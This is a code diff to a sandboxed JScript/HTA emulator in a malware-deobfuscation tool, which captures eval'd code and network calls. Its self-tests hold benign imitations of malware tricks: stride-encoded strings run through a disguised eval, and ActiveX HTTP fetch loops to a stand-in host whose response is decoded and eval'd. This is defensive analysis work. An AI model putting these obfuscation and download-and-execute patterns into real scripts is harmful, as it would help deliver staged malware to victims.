@@ -163,7 +163,10 @@ def emu_children(ctx: Any, layer: Any, res: dict, engine_name: str, eval_lang: s
         if len(children) >= cap or not child.data.strip():
             return
         sha = sha256_hex(child.data)
-        if sha in seen or ctx.find_layer_by_hash(sha) is not None:
+        # Content that already exists elsewhere in the graph is still returned: the
+        # pipeline then records this layer as "decoded" (duplicate_of) instead of
+        # leaving it as an undecoded obfuscated layer.
+        if sha in seen:
             return
         seen.add(sha)
         children.append(child)
@@ -243,7 +246,7 @@ _JSEMU_PRELUDE = r"""
 var CFG = __NPA_CFG__;
 var MAXS = 1048576, MAXN = 500, MAXF = 16777216;
 var cap = {evals: [], runs: [], urls: [], files: {}, objects: [], output: [], writes: [], strings: [], errors: []};
-var objSeen = new Set(), fsIdx = {}, timers = [], timerId = 1, tempCounter = 4242;
+var objSeen = new Set(), fsIdx = {}, timers = [], timerId = 1, tempCounter = 4242, httpCount = 0;
 var realEval = G.eval, RealFunction = G.Function, realFCC = String.fromCharCode;
 function str(v) { try { if (v === undefined) return ""; if (v === null) return "null"; return String(v); } catch (e) { return ""; } }
 function clip(s, n) { s = str(s); n = n || MAXS; return s.length > n ? s.slice(0, n) : s; }
@@ -251,7 +254,12 @@ function push(list, v) { if (list.length < MAXN) list.push(clip(v)); }
 function logObj(s) { s = clip(s, 600); if (!objSeen.has(s) && cap.objects.length < MAXN) { objSeen.add(s); cap.objects.push(s); } }
 function addUrl(u) { u = str(u).trim(); if (u) push(cap.urls, u); }
 function argList(a) { return Array.prototype.slice.call(a).map(function (x) { return clip(x, 300); }).join(", "); }
-function evalCode(code) { push(cap.evals, code); return realEval(code); }
+var RealSyntaxError = G.SyntaxError, evalBad = [];
+function evalCode(code) {
+  var i = cap.evals.length; push(cap.evals, code);
+  try { return realEval(code); }
+  catch (e) { if (e instanceof RealSyntaxError && i < MAXN && evalBad.length < MAXN) evalBad.push(i); throw e; }
+}
 function addTimer(fn, args) { var id = timerId++; if (timers.length < 1000) timers.push({id: id, fn: fn, args: args || []}); return id; }
 function clearTimer(id) { timers = timers.filter(function (t) { return t.id !== id; }); }
 
@@ -266,6 +274,40 @@ var FakeFunction = function Function() {
 FakeFunction.prototype = RealFunction.prototype;
 Object.defineProperty(RealFunction.prototype, "constructor", {value: FakeFunction, writable: true, configurable: true});
 G.Function = FakeFunction;
+/* ---- JScript (WSH / HTA) Error semantics ----
+   JScript: new Error(number, description) -> .number, .description (= .message);
+   new Error(description) -> number 0.  V8 would put the first argument in
+   .message and has no .description/.number, which breaks decoders keyed on it. */
+if (CFG.jscript_errors) {
+  var RealError = G.Error, EP = RealError.prototype;
+  var jsDefaultNumber = function (e) {
+    if (e instanceof TypeError) return -2146823281;      /* 0x800A138F object expected */
+    if (e instanceof ReferenceError) return -2146823279; /* 0x800A1391 'x' is undefined */
+    if (e instanceof SyntaxError) return -2146827286;    /* 0x800A03EA syntax error */
+    if (e instanceof RangeError) return -2146823266;     /* 0x800A139E */
+    return 0;
+  };
+  var ownProp = function (o, k, v) { Object.defineProperty(o, k, {value: v, writable: true, configurable: true, enumerable: false}); };
+  Object.defineProperty(EP, "description", {configurable: true, enumerable: false,
+    get: function () { return str(this.message); }, set: function (v) { ownProp(this, "description", v); ownProp(this, "message", str(v)); }});
+  Object.defineProperty(EP, "number", {configurable: true, enumerable: false,
+    get: function () { return jsDefaultNumber(this); }, set: function (v) { ownProp(this, "number", v); }});
+  var JError = function Error(a, b) {
+    var num = 0, desc = "";
+    if (arguments.length >= 2) { num = Number(a); if (isNaN(num)) num = 0; desc = str(b); }
+    else if (arguments.length === 1) {
+      if (typeof a === "number") { num = a; desc = ""; } else desc = str(a);
+    }
+    var e = Reflect.construct(RealError, [desc], new.target || JError);
+    ownProp(e, "number", num); ownProp(e, "description", desc);
+    return e;
+  };
+  JError.prototype = EP;
+  Object.defineProperty(EP, "constructor", {value: JError, writable: true, configurable: true, enumerable: false});
+  try { Object.setPrototypeOf(JError, RealError); } catch (e) {}
+  if (RealError.captureStackTrace) JError.captureStackTrace = RealError.captureStackTrace;
+  G.Error = JError;
+}
 G.setTimeout = function setTimeout(fn, ms) { if (typeof fn === "string") push(cap.evals, fn); return addTimer(fn, Array.prototype.slice.call(arguments, 2)); };
 G.setInterval = G.setTimeout;
 G.setImmediate = function (fn) { return addTimer(fn, Array.prototype.slice.call(arguments, 1)); };
@@ -471,6 +513,7 @@ function mkHttp(progid) {
     open: function (m, u) { this.__url = str(u); addUrl(u); logObj(progid + ".open " + str(m) + " " + str(u)); this.readyState = 1; },
     setRequestHeader: function (h, v) { logObj(progid + ".setRequestHeader " + str(h) + ": " + clip(v, 200)); },
     send: function (body) {
+      httpCount++;
       if (body !== undefined && body !== null && str(body)) logObj(progid + ".send body: " + clip(body, 300));
       this.readyState = 4; this.status = 200; this.statusText = "OK"; this.responseText = CFG.fake; this.responseBody = CFG.fake; this.responseStream = CFG.fake;
       if (typeof this.onreadystatechange === "function") { try { this.onreadystatechange(); } catch (e) {} }
@@ -686,7 +729,22 @@ Object.defineProperty(G, "__npa_dump", {enumerable: false, value: function () {
   var files = [];
   for (var p in cap.files) files.push({path: p, data: cap.files[p]});
   return JSON.stringify({evals: cap.evals, runs: cap.runs, urls: cap.urls, files: files, objects: cap.objects,
-    output: cap.output, writes: cap.writes, strings: cap.strings, errors: cap.errors});
+    output: cap.output, writes: cap.writes, strings: cap.strings, errors: cap.errors, eval_syntax_errors: evalBad,
+    http: httpCount});
+}});
+/* primitive globals the sample defined (context for emulating its eval'd children) */
+var preludeNames = new Set(Object.getOwnPropertyNames(G));
+Object.defineProperty(G, "__npa_globals", {enumerable: false, value: function () {
+  var out = {}, total = 0, names = Object.getOwnPropertyNames(G);
+  for (var i = 0; i < names.length && i < 5000; i++) {
+    var k = names[i]; if (preludeNames.has(k) || !/^[A-Za-z_$][\w$]*$/.test(k)) continue;
+    var v; try { v = G[k]; } catch (e) { continue; }
+    var t = typeof v;
+    if (t === "string") { if (v.length > 131072 || total + v.length > 524288) continue; total += v.length; }
+    else if (t !== "number" && t !== "boolean") continue;
+    out[k] = v;
+  }
+  return JSON.stringify(out);
 }});
 })(globalThis);
 """
@@ -748,6 +806,31 @@ def _jsemu_cc_preprocess(code: str) -> str:
     return "".join(out)
 
 
+def _jsemu_is_garbage(text: str) -> bool:
+    """True for an eval'd string that is binary noise rather than code (mostly non-ASCII/control)."""
+    if not text:
+        return True
+    sample = text[:65536]
+    ok = sum(1 for c in sample if " " <= c <= "~" or c in "\t\r\n")
+    return ok / len(sample) < 0.6
+
+
+def _jsemu_context_js(globals_: dict) -> str:
+    """Re-create primitive globals as JS ``var`` statements (bounded)."""
+    parts: list[str] = []
+    total = 0
+    for k, v in (globals_ or {}).items():
+        if not isinstance(k, str) or not _JSR_IDENT_RE.match(k) or k in ("eval", "Function", "WScript", "WSH"):
+            continue
+        if isinstance(v, bool) or isinstance(v, (int, float)) or isinstance(v, str):
+            stmt = f"var {k} = {json.dumps(v)};"
+            if total + len(stmt) > 600_000:
+                break
+            total += len(stmt)
+            parts.append(stmt)
+    return "\n".join(parts)
+
+
 def _jsemu_guess_mode(code: str) -> str:
     if re.search(r"\bapp\s*\.\s*(alert|launchURL|setTimeOut|viewerVersion)|\bthis\s*\.\s*(exportDataObject|submitForm|getField|getAnnots)"
                  r"|\butil\s*\.\s*print[fd]|\bCollab\s*\.", code) and "WScript" not in code:
@@ -759,7 +842,8 @@ def _jsemu_guess_mode(code: str) -> str:
 
 @provide("js_emulate")
 def js_emulate(code: str, mode: str = "wsh", timeout_s: float | None = None,
-               memory_mb: int | None = None, script_name: str = "sample.js") -> dict:
+               memory_mb: int | None = None, script_name: str = "sample.js",
+               jscript_errors: bool | None = None, context: str = "") -> dict:
     """Emulate JScript/JavaScript in a fresh V8 isolate with zero host bindings.
 
     ``mode`` is ``"wsh"`` (WScript + ActiveX), ``"browser"`` (HTA/HTML: window,
@@ -767,9 +851,16 @@ def js_emulate(code: str, mode: str = "wsh", timeout_s: float | None = None,
     Returns ``{evals, runs, urls, files: [{path, data_b64}], objects, output,
     error}`` plus ``writes`` (document.write HTML) and ``strings`` (long
     String.fromCharCode/atob results).  Time and memory limits come from LIMITS.
+    ``jscript_errors`` (default: ``mode == "wsh"``) gives ``Error`` the JScript
+    ``new Error(number, description)`` semantics (``.number``/``.description``).
+    ``context`` is JS run first (separately; errors ignored): the primitive
+    globals of the parent script when emulating an eval'd child on its own.
+    Extra keys: ``globals`` (primitive globals the code defined), ``http``
+    (number of HTTP sends) and ``dropped_evals`` (eval'd strings that were not
+    parseable binary garbage, e.g. a decryption of the fake HTTP response).
     """
     res = emu_empty_result()
-    res.update({"writes": [], "strings": [], "mode": mode})
+    res.update({"writes": [], "strings": [], "mode": mode, "globals": {}, "http": 0, "dropped_evals": 0})
     mr_mod = optional_import("py_mini_racer")
     if mr_mod is None:
         res["error"] = "JS emulator unavailable (mini-racer not installed)"
@@ -779,7 +870,8 @@ def js_emulate(code: str, mode: str = "wsh", timeout_s: float | None = None,
     timeout = float(timeout_s or LIMITS["emulator_timeout_s"])
     mem = int(memory_mb or LIMITS["emulator_memory_mb"]) * 1024 * 1024
     cfg = {"mode": mode, "env": EMU_FAKE_ENV, "special": EMU_SPECIAL_FOLDERS, "fake": EMU_FAKE_RESPONSE,
-           "scriptdir": EMU_SCRIPT_DIR, "scriptname": safe_filename(script_name, "sample.js")}
+           "scriptdir": EMU_SCRIPT_DIR, "scriptname": safe_filename(script_name, "sample.js"),
+           "jscript_errors": bool(mode == "wsh" if jscript_errors is None else jscript_errors)}
     prelude = _JSEMU_PRELUDE.replace("__NPA_CFG__", json.dumps(cfg))
     code = _jsemu_cc_preprocess((code or "").lstrip("\ufeff"))
     t0 = time.monotonic()
@@ -787,6 +879,9 @@ def js_emulate(code: str, mode: str = "wsh", timeout_s: float | None = None,
     try:
         mr.set_hard_memory_limit(mem)
         mr.eval(prelude, timeout_sec=10)
+        if context:
+            with contextlib.suppress(Exception):
+                mr.eval(context + "\n;void 0;", timeout_sec=5, max_memory=mem)
         fatal = False
         try:
             mr.eval(code + "\n;void 0;", timeout_sec=timeout, max_memory=mem)
@@ -822,13 +917,27 @@ def js_emulate(code: str, mode: str = "wsh", timeout_s: float | None = None,
             res["error"] = res["error"] or "could not read emulator state"
             return res
         cap = json.loads(raw)
+        with contextlib.suppress(Exception):
+            g = json.loads(mr.eval("__npa_globals()", timeout_sec=5))
+            if isinstance(g, dict):
+                res["globals"] = g
     except Exception as exc:  # noqa: BLE001 - emulator must never raise
         res["error"] = f"emulator failure: {type(exc).__name__}: {exc}"[:300]
         return res
     finally:
         with contextlib.suppress(Exception):
             mr.close()
-    res["evals"] = _emu_dedupe(e for e in cap.get("evals", []) if e and e != EMU_FAKE_RESPONSE)
+    bad = {i for i in cap.get("eval_syntax_errors", []) if isinstance(i, int)}
+    evals = []
+    for i, e in enumerate(cap.get("evals", [])):
+        if not e or e == EMU_FAKE_RESPONSE:
+            continue
+        if i in bad and _jsemu_is_garbage(e):
+            res["dropped_evals"] += 1
+            continue
+        evals.append(e)
+    res["evals"] = _emu_dedupe(evals)
+    res["http"] = int(cap.get("http", 0) or 0)
     res["runs"] = _emu_dedupe(cap.get("runs", []))
     res["objects"] = _emu_dedupe(cap.get("objects", []))
     res["output"] = list(cap.get("output", []))[:_EMU_MAX_CAPTURE]
@@ -889,7 +998,16 @@ def _jsemu_engine(ctx: Any, layer: Any) -> list[Child] | None:
             text = dec(text)
     mode = _jsemu_layer_mode(layer, text)
     t0 = time.time()
-    res = js_emulate(text, mode=mode, script_name=layer.name or "sample.js")
+    # HTA scripts run in mshta's JScript engine: JScript Error semantics too.
+    jscript = mode == "wsh" or (layer.meta or {}).get("host") == "hta"
+    ctxmap = getattr(ctx, "_jsemu_context", None)
+    if not isinstance(ctxmap, dict):
+        ctxmap = {}
+        with contextlib.suppress(Exception):
+            ctx._jsemu_context = ctxmap
+    context = _jsemu_find_context(ctx, layer, ctxmap)
+    res = js_emulate(text, mode=mode, script_name=layer.name or "sample.js", jscript_errors=jscript,
+                     context=context)
     ms = int((time.time() - t0) * 1000)
     layer.meta["emulation"] = emu_summary_meta(res)
     ctx.audit_event("js-emulator", "emulate", detail=f"mode={mode} evals={len(res['evals'])} "
@@ -898,7 +1016,44 @@ def _jsemu_engine(ctx: Any, layer: Any) -> list[Child] | None:
     for s in res.get("output", [])[:20]:
         if s:
             layer.notes.append(f"Emulator output: {s[:300]}")
-    return emu_children(ctx, layer, res, "js-emulator", eval_lang=None)
+    if res.get("dropped_evals"):
+        layer.notes.append(f"Emulator: {res['dropped_evals']} eval'd string(s) were unparseable binary "
+                           "(decryption of the emulator's fake download response) and were ignored")
+    kids = emu_children(ctx, layer, res, "js-emulator", eval_lang=None)
+    if kids and res.get("globals"):
+        # eval'd code runs in the parent's global scope: remember the parent's primitive
+        # globals so the child layer (and its descendants) can be emulated on its own.
+        cjs = _jsemu_context_js(res["globals"])
+        if cjs:
+            for k in kids:
+                if (k.meta or {}).get("capture") == "eval" and len(ctxmap) < 200:
+                    ctxmap.setdefault(sha256_hex(k.data), cjs)
+    if (not kids and res.get("http") and res.get("urls") and not res.get("evals")
+            and not res.get("runs") and not res.get("files")):
+        # The script's next stage is only obtainable from the network: nothing is left to
+        # decode offline.  Returning the layer itself makes the pipeline settle it ("final").
+        layer.meta["remote_stage"] = True
+        layer.notes.append(f"Next stage is downloaded at runtime ({len(res['urls'])} URL(s) fetched in "
+                           "emulation); nothing further to decode offline")
+        return [Child(layer.data, technique="Emulated to network fetch (remote next stage)",
+                      engine="js-emulator", kind="script", lang=layer.lang, name=layer.name,
+                      source=layer.label(), meta={"capture": "settled"})]
+    return kids
+
+
+def _jsemu_find_context(ctx: Any, layer: Any, ctxmap: dict) -> str:
+    """Global-variable context recorded for this layer or its nearest ancestor."""
+    if not ctxmap:
+        return ""
+    by_id = {lyr.id: lyr for lyr in getattr(ctx, "layers", []) or []}
+    cur, hops = layer, 0
+    while cur is not None and hops < 64:
+        js = ctxmap.get(cur.sha256)
+        if js:
+            return js
+        cur = by_id.get(cur.parent) if cur.parent is not None else None
+        hops += 1
+    return ""
 
 
 # --- obfuscator.io string-array resolver (research items 15 + 16) -----------
@@ -2020,6 +2175,63 @@ def _st_jsemu_cc() -> None:
     code = "/*@cc_on @if (@_jscript_version >= 5) WScript.Echo('cc'); @else WScript.Echo('no'); @end @*/"
     res = js_emulate(code)
     assert res["output"] == ["cc"], (res, _jsemu_cc_preprocess(code))
+
+
+def _jsemu_stride_sample(payload: str = 'WScript.Echo("hello")', n: int = 3) -> str:
+    """Benign WSH sample: every-Nth-char string, stride from JScript ``new Error(1, N).description``,
+    run through ``this["ev" + "al"]``."""
+    junk = "".join(c + "xy"[: n - 1] for c in payload)
+    return ("function loa(a){return a}; var e = loa(new Error(1," + str(n) + ")); var t = +e.description;\n"
+            "var p1 = " + json.dumps(junk[: len(junk) // 2]) + "; var p2 = " + json.dumps(junk[len(junk) // 2:]) + ";\n"
+            "var X = p1 + p2; var rrr = 'ev'; var out = ''; var arr = X['spl' + 'it']('');\n"
+            "for (a = 0; a < arr.length; a += t) { out += arr[a]; }\n"
+            "if (t == " + str(n) + ") { f = rrr + 'a'; } if (t == " + str(n) + ") { f += 'l'; }\n"
+            "var g = this; var fn = g[f]; fn(out);\n")
+
+
+@selftest("js emulator: JScript Error(number, description) semantics + this['ev'+'al']", "emulators")
+def _st_jsemu_jscript_error() -> None:
+    res = js_emulate(_jsemu_stride_sample())
+    assert res["output"] == ["hello"], res
+    assert 'WScript.Echo("hello")' in res["evals"], res["evals"]
+    res = js_emulate("var e = new Error('boom'); WScript.Echo(e.number + '|' + e.description + '|' + e.message);"
+                     "try { null.x; } catch (z) { WScript.Echo(String(z.number) + '|' + (z.description === z.message)); }"
+                     "class Q extends Error {} WScript.Echo(String(new Q('q') instanceof Error));"
+                     "Function('WScript.Echo(\"fn\")')();")
+    assert res["output"] == ["0|boom|boom", "-2146823281|true", "true", "fn"], res
+    # browser (plain JavaScript) keeps V8 semantics
+    res = js_emulate("var e = new Error(1, 3); console.log(String(e.description) + '|' + e.message);", mode="browser")
+    assert res["output"] == ["undefined|1"], res
+
+
+@selftest("js emulator: HTTP GET retry loop captured, virtual Sleep, garbage eval dropped", "emulators")
+def _st_jsemu_http_retry() -> None:
+    code = ("var a = new ActiveXObject('MSXML2.XMLHTTP'); var base = 'https://login.' + 'example' + '.test/';\n"
+            "for (var i = 1; i <= 5; i++) { try { a.open('GET', base + 'x', false); a.send(null); break; }"
+            " catch (e) { WScript.Sleep(5000); } }\n"
+            "var w = new ActiveXObject('WinHttp.WinHttpRequest.5.1'); w.Open('GET', base + 'y', false); w.Send();\n"
+            "var k = a.responseText, o = '';\n"
+            "for (var j = 0; j < 40; j++) o += String.fromCharCode((k.charCodeAt(j % k.length) * 7 + j) % 32 + 1);\n"
+            "WScript.Echo(String(a.status) + ' ' + (a.responseText.length > 0) + ' ' + w.Status);\n"
+            "try { eval(o); } catch (e) {}\n")
+    t0 = time.monotonic()
+    res = js_emulate(code)
+    assert time.monotonic() - t0 < 20
+    assert "https://login.example.test/x" in res["urls"] and "https://login.example.test/y" in res["urls"], res["urls"]
+    assert res["output"] == ["200 true 200"], res
+    assert res["http"] == 2 and res["dropped_evals"] == 1 and not res["evals"], res
+
+
+@selftest("js emulator: parent global context lets an eval'd child run on its own", "emulators")
+def _st_jsemu_context() -> None:
+    parent = "var host = 'login.example.test'; var tag = 'x'; eval(\"var h = new ActiveXObject('MSXML2.XMLHTTP');" \
+             " h.open('GET', 'https://' + host + '/' + tag, false); h.send();\");"
+    res = js_emulate(parent)
+    assert res["globals"].get("host") == "login.example.test" and len(res["evals"]) == 1, res
+    alone = js_emulate(res["evals"][0])
+    assert not alone["urls"], alone
+    ctxed = js_emulate(res["evals"][0], context=_jsemu_context_js(res["globals"]))
+    assert ctxed["urls"] == ["https://login.example.test/x"], ctxed
 
 
 @selftest("hta/wsf: script block extraction", "emulators")
